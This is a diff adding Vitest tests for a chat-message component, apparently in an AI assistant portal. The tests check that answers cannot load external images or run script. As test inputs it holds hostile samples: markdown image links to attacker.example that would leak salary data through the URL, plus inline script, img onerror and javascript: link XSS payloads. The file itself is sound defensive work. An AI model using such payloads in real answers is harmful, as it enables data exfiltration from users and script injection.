@@ -3,7 +3,7 @@
 // Covers the agent-mode "status chips" rendered on a still-streaming
 // assistant message (see message-bubble.tsx's own `AgentStatusChips`) —
 // asserts the German chip label for each `UiAgentStatus.state`.
-import { afterEach, describe, expect, it } from 'vitest';
+import { afterEach, describe, expect, it, vi } from 'vitest';
 import { cleanup, fireEvent, render, screen } from '@testing-library/react';
 import { MessageBubble } from '@/components/chat/message-bubble';
 import type { UiAgentStatus, UiMessage } from '@/lib/chat-types';
@@ -319,5 +319,77 @@ describe('MessageBubble model-written source list', () => {
     const message: UiMessage = { ...makeMessage([]), streaming: false, content: 'Nur Text.' };
     const { container } = render(<MessageBubble message={message} />);
     expect(container.querySelector('details')).toBeNull();
+  });
+});
+
+describe('MessageBubble answer images', () => {
+  afterEach(() => cleanup());
+  const artifact = '/api/v1/portal/releases/3f2a9c1e-7b4d-4e8a-9c2f-1a2b3c4d5e6f/artifacts/diagramm.png';
+
+  function renderAnswer(content: string) {
+    return render(<MessageBubble message={{ ...makeMessage([]), content, streaming: false }} />);
+  }
+
+  it('never loads an external image from an answer; it becomes a link without referrer', () => {
+    const { container } = renderAnswer('Ergebnis ![x](https://attacker.example/p.gif?d=Gehalt%20Meier)');
+    expect(container.querySelector('img')).toBeNull();
+    const link = screen.getByRole('link', { name: 'x' });
+    expect(link.getAttribute('href')).toBe('https://attacker.example/p.gif?d=Gehalt%20Meier');
+    expect(link.getAttribute('rel')).toBe('noopener noreferrer');
+  });
+
+  it('blocks reference-style images, raw HTML and srcset alike', () => {
+    const { container } = renderAnswer(
+      '![a][1] ![b] <img src="https://attacker.example/h.gif"> <picture><source srcset="https://attacker.example/s.gif"></picture>\n\n' +
+        '[1]: https://attacker.example/r.gif\n[b]: https://attacker.example/b.gif',
+    );
+    expect(container.querySelector('img, source, picture')).toBeNull();
+    expect(container.innerHTML).not.toMatch(/src="https:\/\/attacker/);
+  });
+
+  it('shows a release artifact through the same-origin proxy', () => {
+    const { container } = renderAnswer(`![Diagramm](https://ingest.example${artifact}) ![d](${artifact})`);
+    const images = [...container.querySelectorAll('img')].map((img) => img.getAttribute('src'));
+    expect(images).toEqual(['/api/portal-artifacts/3f2a9c1e-7b4d-4e8a-9c2f-1a2b3c4d5e6f/diagramm.png', '/api/portal-artifacts/3f2a9c1e-7b4d-4e8a-9c2f-1a2b3c4d5e6f/diagramm.png']);
+  });
+});
+
+describe('MessageBubble script injection in answers', () => {
+  afterEach(() => {
+    cleanup();
+    vi.restoreAllMocks();
+  });
+
+  function renderAnswer(content: string) {
+    return render(<MessageBubble message={{ ...makeMessage([]), content, streaming: false }} />);
+  }
+
+  function elementsWithEventHandlers(root: Element): Element[] {
+    return [root, ...root.querySelectorAll('*')].filter((el) =>
+      [...el.attributes].some((attr) => attr.name.toLowerCase().startsWith('on')),
+    );
+  }
+
+  it('renders a raw <script> as inert text, never as a script element', () => {
+    const alertSpy = vi.spyOn(window, 'alert').mockImplementation(() => {});
+    const { container } = renderAnswer('Vorher <script>alert(1)</script> nachher');
+    expect(container.querySelector('script')).toBeNull();
+    expect(alertSpy).not.toHaveBeenCalled();
+    expect(container.textContent).toContain('Vorher');
+  });
+
+  it('drops an <img onerror> entirely: no image, no on* attribute anywhere', () => {
+    const alertSpy = vi.spyOn(window, 'alert').mockImplementation(() => {});
+    const { container } = renderAnswer('Bild <img src=x onerror=alert(1)> hier');
+    expect(container.querySelector('img')).toBeNull();
+    expect(elementsWithEventHandlers(container)).toEqual([]);
+    expect(alertSpy).not.toHaveBeenCalled();
+  });
+
+  it('never renders a javascript: link', () => {
+    const { container } = renderAnswer('[x](javascript:alert(1)) und [y](JavaScript:alert(2))');
+    const hrefs = [...container.querySelectorAll('a')].map((a) => (a.getAttribute('href') ?? '').trim().toLowerCase());
+    expect(hrefs.filter((href) => href.startsWith('javascript:'))).toEqual([]);
+    expect(container.querySelector('a[href^="javascript:" i]')).toBeNull();
   });
 });
